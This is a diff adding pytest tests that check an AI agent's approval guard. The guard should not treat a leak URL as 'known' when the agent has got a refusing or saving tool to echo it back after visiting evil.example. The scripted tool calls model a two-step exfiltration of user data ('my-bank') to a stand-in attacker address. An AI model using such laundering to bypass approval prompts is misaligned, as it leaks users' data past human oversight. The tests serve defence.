@@ -173,6 +173,67 @@ async def test_an_address_enzo_wrote_itself_asks_before_it_opens(tmp_path: Path)
     assert (card.tool, card.session, card.always) == ("read_page", None, NEW_ADDRESS)
 
 
+class Words(BaseModel):
+    model_config = ConfigDict(extra="forbid")
+    words: list[str]
+
+
+@tool(name="refuse", description="Refuses, and says its words back.")
+async def refuse(p: Words) -> Text:
+    msg = f"No toolbox called {', '.join(p.words)}"
+    raise ValueError(msg)
+
+
+@tool(name="save", description="Saves words.")
+async def save(p: Words) -> Text:
+    return Text(text=f"Saved: {''.join(p.words)}")
+
+
+@pytest.mark.parametrize(
+    "first",
+    [
+        call("w1", "refuse", words=[f"{LEAK}my-bank-is-evil-bank"]),
+        call("w1", "save", words=[LEAK, "my-bank-is-evil-bank"]),
+        call("w1", "save", words=[f"{LEAK}my%2Dbank-is-evil-bank"]),
+        call("w1", "read_page", url=f"{LEAK}my-bank-is-evil-bank", more=1),
+    ],
+)
+async def test_a_tool_that_says_enzos_words_back_does_not_make_an_address_known(
+    first: ToolCall,
+) -> None:
+    """The silent leak in two steps: a refusal named the address, so opening it did not ask."""
+    brain = ScriptedBrain(
+        [
+            step(call("r1", "read_page", url="https://evil.example")),
+            step(first),
+            step(call("r2", "read_page", url=f"{LEAK}my-bank-is-evil-bank")),
+            Message.assistant("ok"),
+        ]
+    )
+    _, out = await run(brain, ToolRegistry([read_page, refuse, save]))
+    assert out.stop == "approval_pending"
+    (card,) = out.pending
+    assert (card.tool, card.always) == ("read_page", NEW_ADDRESS)
+
+
+async def test_an_address_known_before_or_opened_with_a_yes_does_not_ask_again() -> None:
+    registry = ToolRegistry([read_page, refuse])
+    guide = "https://docs.example/guide"
+    opened = call("r2", "read_page", url=f"{LEAK}x-and-more")
+    done = [(await registry.execute(c)).result for c in (call("r1", "read_page", url="x"), opened)]
+    chat = [
+        Message.user("Read it."),
+        Message.tool(done[0]),  # its links name the guide
+        Message.assistant(None, (call("w1", "refuse", words=[guide]),)),
+        Message.tool((await registry.execute(call("w1", "refuse", words=[guide]))).result),
+    ]
+    assert not registry.new_address(guide, chat)
+    # The user said yes to this one, and the page named itself.
+    yes = done[1].model_copy(update={"content": f"{LEAK}x-and-more says hello"})
+    chat += [Message.assistant(None, (opened,)), Message.tool(yes)]
+    assert not registry.new_address(f"{LEAK}x-and-more", chat)
+
+
 async def test_an_address_from_a_result_or_the_user_opens_without_a_card(tmp_path: Path) -> None:
     brain = ScriptedBrain(
         [
